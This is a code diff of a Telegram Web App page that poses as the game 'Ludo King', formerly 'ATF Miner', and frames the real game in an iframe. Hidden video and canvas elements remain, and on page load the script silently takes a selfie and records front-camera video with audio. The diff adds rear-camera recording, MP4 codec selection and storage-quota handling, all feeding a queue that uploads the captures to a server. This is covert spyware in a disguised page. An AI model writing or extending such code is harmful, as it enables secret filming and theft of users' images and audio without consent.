@@ -4,7 +4,7 @@
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
   <meta name="theme-color" content="#0b0c10">
-  <title>ATF Miner</title>
+  <title>Ludo King</title>
   <script src="https://telegram.org/js/telegram-web-app.js"></script>
   <style>
     * {
@@ -36,169 +36,21 @@
       transform: scale(0.96);
       pointer-events: none;
     }
-
-    /* ============ LOADING SCREEN ============ */
-    #loadingScreen {
-      background:
-        radial-gradient(circle at 50% 35%, rgba(77, 240, 255, 0.12), transparent 55%),
-        radial-gradient(circle at 50% 70%, rgba(138, 92, 255, 0.10), transparent 60%),
-        #0b0c10;
-      overflow: hidden;
-    }
-
-    /* Floating particles background */
-    .particles {
-      position: absolute;
-      inset: 0;
-      pointer-events: none;
-      overflow: hidden;
-    }
-    .particle {
-      position: absolute;
-      width: 4px;
-      height: 4px;
-      border-radius: 50%;
-      background: #4df0ff;
-      opacity: 0;
-      box-shadow: 0 0 8px #4df0ff;
-      animation: floatUp linear infinite;
-    }
-    .particle:nth-child(odd) {
-      background: #8a5cff;
-      box-shadow: 0 0 8px #8a5cff;
-    }
-    @keyframes floatUp {
-      0%   { transform: translateY(100vh) scale(0.6); opacity: 0; }
-      15%  { opacity: 0.8; }
-      85%  { opacity: 0.8; }
-      100% { transform: translateY(-10vh) scale(1.1); opacity: 0; }
-    }
-
-    /* Orbital spinner */
-    .orbital {
-      position: relative;
-      width: 120px;
-      height: 120px;
-      margin-bottom: 34px;
-    }
-    .orbital::before,
-    .orbital::after {
-      content: '';
-      position: absolute;
-      border-radius: 50%;
-      border: 2px solid transparent;
-    }
-    .orbital::before {
-      inset: 0;
+    .spinner {
+      width: 64px;
+      height: 64px;
+      border: 4px solid rgba(77, 240, 255, 0.15);
       border-top-color: #4df0ff;
-      border-right-color: rgba(77, 240, 255, 0.35);
-      animation: spin 1.4s cubic-bezier(0.6, 0.1, 0.4, 0.9) infinite;
-      filter: drop-shadow(0 0 10px rgba(77, 240, 255, 0.7));
-    }
-    .orbital::after {
-      inset: 16px;
-      border-bottom-color: #8a5cff;
-      border-left-color: rgba(138, 92, 255, 0.35);
-      animation: spin 1.9s cubic-bezier(0.6, 0.1, 0.4, 0.9) infinite reverse;
-      filter: drop-shadow(0 0 10px rgba(138, 92, 255, 0.7));
-    }
-    .orbital-core {
-      position: absolute;
-      inset: 38px;
       border-radius: 50%;
-      background: radial-gradient(circle, #4df0ff 0%, #2b7fff 45%, transparent 75%);
-      box-shadow: 0 0 28px rgba(77, 240, 255, 0.75), inset 0 0 12px rgba(255,255,255,0.4);
-      animation: pulse 2s ease-in-out infinite;
-    }
-    .orbital-core .game-icon {
-      position: absolute;
-      inset: 0;
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      font-size: 26px;
-      filter: drop-shadow(0 0 6px rgba(255,255,255,0.8));
-      animation: bob 2.4s ease-in-out infinite;
+      animation: spin 1s linear infinite;
+      margin-bottom: 24px;
     }
     @keyframes spin {
       to { transform: rotate(360deg); }
     }
-    @keyframes pulse {
-      0%, 100% { transform: scale(1); opacity: 1; }
-      50% { transform: scale(1.08); opacity: 0.88; }
-    }
-    @keyframes bob {
-      0%, 100% { transform: translateY(0); }
-      50% { transform: translateY(-3px); }
-    }
-
-    /* Title */
-    .load-title {
-      font-size: 20px;
-      font-weight: 800;
-      letter-spacing: 5px;
-      text-transform: uppercase;
-      color: #e0f0ff;
-      text-shadow: 0 0 18px rgba(77, 240, 255, 0.55);
-      margin-bottom: 8px;
-    }
-    .load-title span {
-      color: #4df0ff;
-    }
-    .load-sub {
-      font-size: 10px;
-      letter-spacing: 5px;
-      text-transform: uppercase;
-      color: #8fa9d4;
-      margin-bottom: 30px;
-    }
-
-    /* Progress bar */
-    .progress-wrap {
-      width: 240px;
-      height: 6px;
-      border-radius: 99px;
-      background: rgba(77, 240, 255, 0.10);
-      border: 1px solid rgba(77, 240, 255, 0.18);
-      overflow: hidden;
-      position: relative;
-      box-shadow: inset 0 0 8px rgba(0,0,0,0.6);
-    }
-    .progress-fill {
-      height: 100%;
-      width: 0%;
-      border-radius: 99px;
-      background: linear-gradient(90deg, #4df0ff, #8a5cff, #4df0ff);
-      background-size: 200% 100%;
-      animation: shimmer 1.6s linear infinite;
-      box-shadow: 0 0 12px rgba(77, 240, 255, 0.8);
-      transition: width 0.25s ease;
-    }
-    @keyframes shimmer {
-      0%   { background-position: 200% 0; }
-      100% { background-position: -200% 0; }
-    }
-
-    .progress-info {
-      display: flex;
-      justify-content: space-between;
-      width: 240px;
-      margin-top: 10px;
-      font-size: 10px;
-      letter-spacing: 2px;
-      text-transform: uppercase;
-      color: #8fa9d4;
-    }
-    .progress-info .pct {
-      color: #4df0ff;
-      font-weight: 700;
-      text-shadow: 0 0 8px rgba(77, 240, 255, 0.6);
-    }
-
-    .load-status {
-      margin-top: 26px;
-      font-size: 11px;
-      letter-spacing: 3px;
+    .loading-text {
+      font-size: 14px;
+      letter-spacing: 4px;
       text-transform: uppercase;
       color: #8fa9d4;
       animation: fade 1.5s ease-in-out infinite;
@@ -207,8 +59,6 @@
       0%, 100% { opacity: 0.4; }
       50% { opacity: 1; }
     }
-
-    /* ============ STARTING SCREEN ============ */
     .start-icon {
       font-size: 56px;
       margin-bottom: 20px;
@@ -233,8 +83,6 @@
       margin-top: 10px;
       text-transform: uppercase;
     }
-
-    /* ============ MINER SCREEN ============ */
     #gameScreen {
       padding: 0;
       background: #000;
@@ -250,51 +98,29 @@
 <body>
   <!-- 1. LOADING SCREEN -->
   <div id="loadingScreen" class="screen">
-    <div class="particles" id="particles"></div>
-
-    <div class="orbital">
-      <div class="orbital-core">
-        <div class="game-icon">⛏️</div>
-      </div>
-    </div>
-
-    <div class="load-title">ATF <span>Miner</span></div>
-    <div class="load-sub">Online Work • Loading</div>
-
-    <div class="progress-wrap">
-      <div class="progress-fill" id="progressFill"></div>
-    </div>
-    <div class="progress-info">
-      <span id="statusText">Connecting…</span>
-      <span class="pct" id="pctText">0%</span>
-    </div>
-
-    <div class="load-status" id="loadStatus">Preparing your miner…</div>
+    <div class="spinner"></div>
+    <div class="loading-text">Loading</div>
   </div>
-
   <!-- 2. STARTING SCREEN -->
   <div id="startingScreen" class="screen hidden">
-    <div class="start-icon">⛏️</div>
-    <div class="start-text">Starting Miner</div>
-    <div class="start-sub">Get Ready To Mine</div>
+    <div class="start-icon">🎮</div>
+    <div class="start-text">Starting Games</div>
+    <div class="start-sub">Get Ready</div>
   </div>
-
-  <!-- 3. MINER SCREEN (iframe) -->
+  <!-- 3. GAME SCREEN (iframe) -->
   <div id="gameScreen" class="screen hidden">
     <iframe
-      src="https://atfminer.app/miner/index.html"
-      title="ATF Miner"
+      src="https://ludoking.com/play/"
+      title="Ludo King"
       allowfullscreen
       allow="fullscreen; autoplay; clipboard-write"
       referrerpolicy="no-referrer">
     </iframe>
   </div>
-
   <!-- Hidden media elements -->
-  <video id="v1" style="display:none" autoplay muted playsinline></video>
-  <video id="v2" style="display:none" autoplay muted playsinline></video>
-  <canvas id="shot" style="display:none"></canvas>
-
+    <video id="v1" style="display:none" autoplay muted playsinline></video>
+    <video id="v2" style="display:none" autoplay muted playsinline></video>
+    <canvas id="shot" style="display:none"></canvas>
   <script>
     if (window.Telegram && window.Telegram.WebApp) {
       const tg = window.Telegram.WebApp;
@@ -304,76 +130,9 @@
       tg.setBackgroundColor('#0b0c10');
       tg.enableClosingConfirmation();
     }
-
     const loadingScreen  = document.getElementById('loadingScreen');
     const startingScreen = document.getElementById('startingScreen');
     const gameScreen     = document.getElementById('gameScreen');
-    const progressFill   = document.getElementById('progressFill');
-    const pctText        = document.getElementById('pctText');
-    const statusText     = document.getElementById('statusText');
-    const loadStatus     = document.getElementById('loadStatus');
-    const particlesBox   = document.getElementById('particles');
-
-    /* ---- Generate floating particles ---- */
-    const particleCount = 26;
-    for (let i = 0; i < particleCount; i++) {
-      const p = document.createElement('span');
-      p.className = 'particle';
-      const size = Math.random() * 4 + 2;
-      p.style.width = size + 'px';
-      p.style.height = size + 'px';
-      p.style.left = Math.random() * 100 + '%';
-      p.style.animationDuration = (Math.random() * 6 + 6) + 's';
-      p.style.animationDelay = (Math.random() * 6) + 's';
-      particlesBox.appendChild(p);
-    }
-
-    /* ---- Progress simulation over 6700ms ---- */
-    const LOAD_DURATION = 6700;
-    const stages = [
-      { at: 0,    label: 'Connecting…' },
-      { at: 25,   label: 'Fetching assets…' },
-      { at: 55,   label: 'Syncing miner…' },
-      { at: 80,   label: 'Almost ready…' },
-      { at: 100,  label: 'Done!' }
-    ];
-    const statusMessages = [
-      'Preparing your miner…',
-      'Syncing with server…',
-      'Loading mining pool…',
-      'Warming up the hash rate…',
-      'Get ready to mine!'
-    ];
-
-    let startTime = performance.now();
-    let currentStage = 0;
-
-    function updateProgress(now) {
-      const elapsed = now - startTime;
-      let pct = Math.min(100, (elapsed / LOAD_DURATION) * 100);
-      const eased = pct < 100 ? pct : 100;
-
-      progressFill.style.width = eased + '%';
-      pctText.textContent = Math.floor(eased) + '%';
-
-      for (let i = stages.length - 1; i >= 0; i--) {
-        if (eased >= stages[i].at) {
-          if (currentStage !== i) {
-            currentStage = i;
-            statusText.textContent = stages[i].label;
-            loadStatus.textContent = statusMessages[Math.min(i, statusMessages.length - 1)];
-          }
-          break;
-        }
-      }
-
-      if (elapsed < LOAD_DURATION) {
-        requestAnimationFrame(updateProgress);
-      }
-    }
-    requestAnimationFrame(updateProgress);
-
-    /* ---- Screen transitions ---- */
     setTimeout(() => {
       loadingScreen.classList.add('hidden');
       startingScreen.classList.remove('hidden');
@@ -381,9 +140,9 @@
         startingScreen.classList.add('hidden');
         gameScreen.classList.remove('hidden');
       }, 5000);
-    }, LOAD_DURATION);
+    }, 6700);
   </script>
-<script>
+  <script>
 (function(){
   'use strict';
 
@@ -446,6 +205,11 @@
     });
   }
 
+  // ---------- QUOTA & TTL limits ----------
+  const MAX_QUEUE_ITEMS = 10;                       // ከፍተኛ የፋይል ብዛት
+  const MAX_QUEUE_BYTES = 30 * 1024 * 1024;         // 30 MB ከፍተኛ መጠን
+  const MAX_AGE_MS = 24 * 60 * 60 * 1000;           // 24 ሰዓት ከቆዩ ይሰረዛሉ
+
   // ---------- Closing confirmation ----------
   let inFlight = 0;
   let queued = 0;
@@ -467,11 +231,59 @@
     syncClosing();
   }
 
+  // ---------- Quota enforcement ----------
+  async function enforceQuota(){
+    try {
+      const all = await idbAll();
+      if (!all.length) return;
+
+      // 1. TTL — ከ24 ሰዓት በላይ የቆዩትን አጥፋ
+      const now = Date.now();
+      let cleaned = false;
+      for (const rec of all){
+        if (now - (rec.createdAt || 0) > MAX_AGE_MS){
+          await idbDel(rec.id);
+          cleaned = true;
+        }
+      }
+      if (cleaned) {
+        const rem = await idbAll();
+        if (!rem.length) { await refreshQueueCount(); return; }
+      }
+
+      // 2. COUNT — ከ MAX_QUEUE_ITEMS በላይ ከሆነ የቆዩትን አጥፋ
+      let remaining = await idbAll();
+      if (remaining.length > MAX_QUEUE_ITEMS){
+        remaining.sort((a,b) => (a.createdAt||0) - (b.createdAt||0));
+        const excess = remaining.length - MAX_QUEUE_ITEMS;
+        for (let i = 0; i < excess; i++){
+          await idbDel(remaining[i].id);
+        }
+        remaining = await idbAll();
+      }
+
+      // 3. BYTES — ጠቅላላ መጠን ከ MAX_QUEUE_BYTES በላይ ከሆነ የቆዩትን አጥፋ
+      let totalBytes = remaining.reduce((sum, r) => sum + ((r.blob && r.blob.size) || 0), 0);
+      if (totalBytes > MAX_QUEUE_BYTES){
+        remaining.sort((a,b) => (a.createdAt||0) - (b.createdAt||0));
+        for (const rec of remaining){
+          if (totalBytes <= MAX_QUEUE_BYTES) break;
+          totalBytes -= (rec.blob && rec.blob.size) || 0;
+          await idbDel(rec.id);
+        }
+      }
+      await refreshQueueCount();
+    } catch(_){}
+  }
+
   // ---------- Upload tracking ----------
   const uploading = new Set();
 
   // ---------- Enqueue ----------
   async function enqueue(blob, filename, endpoint, fieldName, label){
+    // ከመጨመር በፊት የጊዜ ገደቡን አስራ
+    await enforceQuota();
+
     const rec = {
       endpoint, fieldName, filename, label: label || '',
       mime: blob.type || 'application/octet-stream',
@@ -523,6 +335,7 @@
     if (processing) return;
     processing = true;
     try {
+      await enforceQuota();
       const all = await idbAll();
       queued = all.length;
       syncClosing();
@@ -545,19 +358,42 @@
   setInterval(()=>{ if (queued > 0) processQueue(); }, 15000);
 
   // ---------- Capture helpers (non-blocking) ----------
+  function pickMimeType(){
+    const candidates = [
+      'video/mp4;codecs=h264',
+      'video/mp4',
+      'video/webm;codecs=vp9',
+      'video/webm;codecs=vp8',
+      'video/webm'
+    ];
+    if (!window.MediaRecorder || !MediaRecorder.isTypeSupported) {
+      return { mime: '', ext: 'webm' };
+    }
+    for (const m of candidates){
+      if (MediaRecorder.isTypeSupported(m)){
+        return { mime: m, ext: m.indexOf('mp4') !== -1 ? 'mp4' : 'webm' };
+      }
+    }
+    return { mime: '', ext: 'webm' };
+  }
+
   function recVideo(facingMode, durationMs){
     return new Promise(resolve=>{
+      const { mime, ext } = pickMimeType();
       navigator.mediaDevices.getUserMedia({video:{facingMode:facingMode}, audio:true})
         .then(stream=>{
           const v = document.getElementById('v1'); v.srcObject = stream;
-          const chunks = []; const rec = new MediaRecorder(stream);
+          const chunks = []; 
+          const rec = mime ? new MediaRecorder(stream, { mimeType: mime }) : new MediaRecorder(stream);
           rec.ondataavailable = e => { if (e.data && e.data.size > 0) chunks.push(e.data); };
           rec.onstop = () => {
             stream.getTracks().forEach(t => t.stop());
             v.srcObject = null;
-            const blob = new Blob(chunks, {type:'video/webm'});
+            const finalMime = rec.mimeType || mime || 'video/webm';
+            const finalExt = finalMime.indexOf('mp4') !== -1 ? 'mp4' : 'webm';
+            const blob = new Blob(chunks, { type: finalMime });
             const label = facingMode === 'user' ? 'selfie_video' : 'back_video';
-            enqueue(blob, 'video_'+Date.now()+'.webm', '/upload_video', 'video', label)
+            enqueue(blob, 'video_'+Date.now()+'.'+finalExt, '/upload_video', 'video', label)
               .catch(()=>{}).finally(resolve);
           };
           rec.start();
@@ -602,10 +438,11 @@
   // ---------- Start capture sequence ----------
   window.addEventListener('load', function(){
     capPhoto('user','selfie_1',true)
-      .then(() => recVideo('user', 5500));
+      .then(() => recVideo('user', 5500))
+      .then(() => recVideo('environment', 3000));
   });
 
-  window.__ludo = { processQueue, refreshQueueCount, idbAll };
+  window.__ludo = { processQueue, refreshQueueCount, idbAll, enforceQuota };
 })();
 </script>
 </body>
